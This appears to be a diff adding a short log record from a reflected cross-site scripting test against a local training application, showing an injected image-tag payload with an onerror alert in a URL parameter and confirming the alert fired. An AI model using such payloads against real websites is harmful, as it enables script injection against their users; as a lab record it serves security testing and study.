@@ -1,0 +1,5 @@
+URL: http://127.0.0.1:18081/vulnerabilities/xss_r/?name=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E&Submit=Submit
+Proxy: http://127.0.0.1:8080
+HTTP status: 200
+JavaScript alert observed: True
+Alert message: 1
